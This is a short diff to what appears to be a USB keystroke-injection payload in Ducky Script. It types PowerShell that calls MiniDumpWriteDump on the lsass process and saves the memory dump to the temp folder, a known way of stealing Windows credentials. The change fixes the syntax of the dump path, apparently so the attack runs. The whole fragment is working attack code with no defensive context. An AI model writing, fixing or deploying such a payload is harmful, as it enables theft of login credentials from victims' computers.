@@ -19,7 +19,7 @@ STRING  f,int t,IntPtr a,IntPtr u,IntPtr c);' -Name D -PassThru;$p=Get-Process
 STRING  lsass;$f=[IO.File]::Create($env:TEMP+'\l.dmp');$k::MiniDumpWriteDump($p.Handle,$p.Id,$f.SafeFi
 STRING leHandle.DangerousGetHandle(),2,[IntPtr]::Zero,[IntPtr]::Zero,[IntPtr]::Zero)|Out-Null;$f.Close
 STRING ();UD
-STRING  $env:TEMP+'\l.dmp'"
+STRING  ($env:TEMP+'\l.dmp')"
 ENTER
 DELAY 2500
 ALT y
